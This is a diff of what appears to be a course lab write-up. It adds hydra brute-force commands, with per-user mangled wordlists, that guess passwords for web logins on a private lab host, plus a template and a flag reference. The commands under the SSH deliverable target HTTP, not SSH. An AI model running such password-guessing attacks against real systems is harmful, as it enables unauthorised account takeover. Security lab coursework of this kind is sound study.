@@ -104,3 +104,34 @@ Deliverable 5.  For at least 3 shire staff, bypass authentication on the protect
 ![image](https://github.com/Duncanqwe/SEC-335/assets/70866959/08effd28-906b-4283-9a34-2169c553558f)
 ![image](https://github.com/Duncanqwe/SEC-335/assets/70866959/a4a52c86-bdee-437b-961d-b01b539e2441)
 
+```
+hydra -l frodo -P frodo.rsmangled.txt -s 80 -f 10.0.5.21 http-get /admin/ 
+hydra -l bilbo -P bilbo.rsmangled.txt -s 80 -f 10.0.5.21 http-get /admin/ 
+hydra -l samwise -P samwise.rsmangled.txt -s 80 -f 10.0.5.21 http-get /admin/ 
+hydra -l pippin -P pippin.rsmangled.txt -s 80 -f 10.0.5.21 http-get /admin/
+```
+
+Deliverable 6.  Submit screenshots of your tool of choice reporting successful ssh password guesses of at least 3 member's linux accounts.
+![image](https://github.com/Duncanqwe/SEC-335/assets/70866959/8a97cf2f-01be-48de-b2d5-8fe578915ac3)
+![image](https://github.com/Duncanqwe/SEC-335/assets/70866959/5f48c0e5-295a-400d-8554-23bc10063a2e)
+![image](https://github.com/Duncanqwe/SEC-335/assets/70866959/c7e4be91-28d9-4d37-ae01-edcfe89a31c2)
+![image](https://github.com/Duncanqwe/SEC-335/assets/70866959/64038b86-60bb-45b7-bb57-d76078a1b8fa)
+
+```
+hydra -l frodo.baggins -P frodo.rsmangled.txt -s 80 -f 10.0.5.21 http-get /cgi-bin/ 
+hydra -l bilbo.baggins -P bilbo.rsmangled.txt -s 80 -f 10.0.5.21 http-get /cgi-bin/ 
+hydra -l samwise.gamgee -P samwise.rsmangled.txt -s 80 -f 10.0.5.21 http-get /cgi-bin/ 
+hydra -l pippin.took -P pippin.rsmangled.txt -s 80 -f 10.0.5.21 http-get /cgi-bin/ 
+```
+
+
+### Hydra using HTTP
+
+* Template: `hydra -l (username) -P (wordlist) -s (port) -f (ip) http-get /(page)/`
+* EX: `hydra -l frodo -P samwise.rsmangled.txt -s 80 -f 10.0.5.21 http-get /admin/`
+* Flags:
+> * -l login/username
+> * -P  | File for wordlist
+> * -s  | Port
+> * -f   | Exit after the first found login/password pair
+> * -t   | Run TASKS number of connects in parallel
